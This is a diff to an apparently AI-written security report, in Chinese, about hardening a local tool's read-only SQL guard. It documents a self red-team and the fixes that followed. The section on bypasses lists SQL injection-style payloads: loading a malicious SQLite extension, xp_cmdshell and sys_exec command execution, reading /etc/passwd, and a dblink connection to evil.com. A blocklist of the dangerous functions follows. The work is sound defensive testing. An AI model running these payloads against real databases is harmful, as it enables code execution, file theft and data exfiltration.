@@ -101,9 +101,64 @@ file:// 用户的数据增强功能直接失效。
 README 写「接口共 8 个」，按代码实测是 **14 个**（漏了 `/api/csv/summary`、`/api/logs`、
 `/api/db/types`、`/api/db/test`、`/api/db/tables`、`/api/db/query`）。已订正 ✓
 
+## 4b. 红队复测：初版守卫被绕过 10/15 条（已加固）
+
+第一版只读守卫上线后我**对自己的实现做了红队测试**，结果很不体面：
+**15 条绕过手法里 10 条原样放行**。根因是它只做「首词白名单 + 少量写关键字」，
+而真正危险的语句**都以白名单首词开头**：
+
+| 绕过手法 | 后果 |
+| --- | --- |
+| `SELECT load_extension('/tmp/evil.so')` | SQLite 加载 .so → **任意代码执行** |
+| `SELECT xp_cmdshell('whoami')` | MSSQL **命令执行** |
+| `SELECT lo_export(1234, '/tmp/x')` / `pg_write_file(...)` | PostgreSQL **任意文件写** |
+| `SELECT lo_import('/etc/passwd')` / `pg_read_file(...)` | PostgreSQL **任意文件读** |
+| `SELECT * FROM OPENROWSET(BULK N'/etc/passwd', ...)` | MSSQL **读文件** |
+| `SELECT sys_exec('id')` / `load_file(...)` | MySQL UDF 命令执行 / 读文件 |
+| `SELECT * FROM dblink('host=evil.com', ...)` | PostgreSQL **外连**（数据外泄 / SSRF） |
+| `SELECT 1 /**/ INTO /**/ OUTFILE '/tmp/x'` | **注释打穿** `\binto\s+outfile\b` 的 `\s+` |
+
+### 加固一：剥注释 + 危险函数黑名单
+
+- **扫描前先剥注释**（`/*…*/`、`--…`、`#…`）：换成一个**空格**而非空串，
+  否则会把两侧的词粘成新标识符。MySQL 条件注释 `/*!…*/` 里的内容**会被执行**，
+  所以只脱标记、保留内容 ✓。
+  这同时修掉一个**假阳性**：`SELECT * FROM t; -- done` 此前被堆叠检查误拒 ✓。
+- **危险函数黑名单**（27 个）：`load_extension`/`lo_import`/`lo_export`/`pg_read_file`/
+  `pg_write_file`/`pg_ls_dir`/`xp_cmdshell`/`openrowset`/`openquery`/`sys_exec`/`dblink`/
+  `writefile`/`readfile`/`load_file`/`utl_file`/`utl_http`/`dbms_java`/`sp_oacreate` 等。
+- 复测：**15 条绕过 → 全部拒绝；10 条正常查询 → 全部放行、零误伤** ✓
+  （含 `SELECT update_time FROM logs`、``SELECT `update` FROM `delete_log` ``、
+  `SELECT lo_import_count FROM t` —— `\b` 词边界 + 先剥离字面量与引号标识符，不会误伤子串）。
+
+> 有一条我一开始误判为「仍绕过」：`SELECT 1 /* ; DROP TABLE users */ FROM t`。
+> 实际上 DROP 在**块注释内**，数据库同样当注释处理、永不执行 —— 是我的测试用例标错了，不是缺陷。
+
+### 加固二：连接层只读（真正的兜底）
+
+**黑名单永远不可能完备**（各方言、扩展、UDF 层出不穷），所以第二层防线放在驱动：
+
+- `sqlite` → `file:<abs>?mode=ro` + `uri=True`（路径里的 `?`/`#` 用 `pathname2url` 转义）；
+- `duckdb` → `connect(path, read_only=True)`（老版本无此参数则回退）；
+- `postgresql`（psycopg2）→ `conn.set_session(readonly=True)`；
+- `mysql` → `SET SESSION TRANSACTION READ ONLY`；`oracle`/`dameng` → `SET TRANSACTION READ ONLY`；
+- `:memory:` 无落盘数据可保护且不支持 `mode=ro`，保持原样 ✓。
+
+**真库端到端实测**（本机只有 stdlib `sqlite3` 可用，因此这条是**真验证**而非推断）：
+
+| 步骤 | 结果 |
+| --- | --- |
+| 经守卫送 INSERT/DELETE/DROP/load_extension | ✓ 守卫全部拒绝 |
+| **绕过守卫**直接把写语句送 `_db_sql_exec` | ✓ 驱动拒绝：`attempt to write a readonly database` |
+| 正常 `SELECT id,name FROM users` | ✓ 返回 `[[1,alice],[2,bob]]` |
+| 事后检查磁盘上的库 | ✓ 数据与表结构**均未改动**（表仍只有 `users`） |
+
+会话级只读为 **best-effort**：失败时记 WARNING 并继续（此时仍有关键字守卫作第一层），
+不因为「设不上只读」就把正常查询全堵死。
+
 ## 5. 验证
 
-`test/server.assert.py`：18 → **28 条**（新增 10 条，已进 CI）
+`test/server.assert.py`：18 → **33 条**（新增 15 条，已进 CI）
 
 - 写操作 SQL 全部被拒（9 条恶意输入）；
 - 只读 SQL 全部放行、无假阳性（8 条正常查询）；
@@ -120,12 +175,14 @@ README 写「接口共 8 个」，按代码实测是 **14 个**（漏了 `/api/c
 - **无 Origin 的请求一律放行**：这是设计取舍（CLI / 测试脚本需要），但意味着
   **本机任意进程**都能调用全部端点。若要收紧，需要引入启动时生成的一次性令牌
   （写入本地文件、前端读取后随请求带上）—— 改动面较大，本轮未做 ⚠️。
-- **只读守卫是关键字级的**，不是真正的 SQL 解析器。已用「先剥离字面量与引号标识符 + `\b` 词边界」
-  压掉主要假阳性，但**方言差异**（各家数据库的注释语法 `/* */`、`--`、条件注释 `/*! */`，
-  以及 MySQL 的 `HANDLER`、`LOAD DATA LOCAL INFILE` 等）没有逐一覆盖 ⚠️。
-  彻底做法是用驱动侧的只读连接/只读账号，或引入 SQL 解析器 —— 均属后续立项。
-- **未验证真实数据库上的行为**：本机没有可连的 MySQL/PostgreSQL 实例，
-  所以「`INTO OUTFILE` 真能写文件」是**基于语义的推断**，实测只证明了
+- **关键字守卫仍不完备**（这是原理性的，不是遗漏）：黑名单覆盖不了所有方言/扩展/UDF。
+  注释语法（`/* */`、`--`、`#`、MySQL 条件注释 `/*! */`）已处理 ✓，但新的危险函数仍可能漏网 ⚠️。
+  **兜底已下沉到连接层只读**，所以即使文本检查被绕过，驱动仍会拒绝写入（sqlite 已真库验证 ✓）。
+  更彻底的做法是使用**只读数据库账号** —— 那属于部署侧配置，建议在文档里作为推荐做法。
+- **只有 sqlite 的只读连接经过真库验证**：本机仅装了 stdlib `sqlite3`，
+  其余方言（MySQL/PG/MSSQL/Oracle/达梦/ClickHouse）既无驱动也无实例，
+  其「会话级只读」语句取自各数据库文档，**未在真实实例上验证** ⚠️。
+  同理「`INTO OUTFILE` 真能写文件」是**基于语义的推断**；实测证明的是
   「这类语句此前会被原样放行、现在会被拒绝」✓。
 - **前端评审未完成**：`frontend-review` 两次委派因 provider 超时失败、零产出，
   已改用云端模型重派，结果待回收。
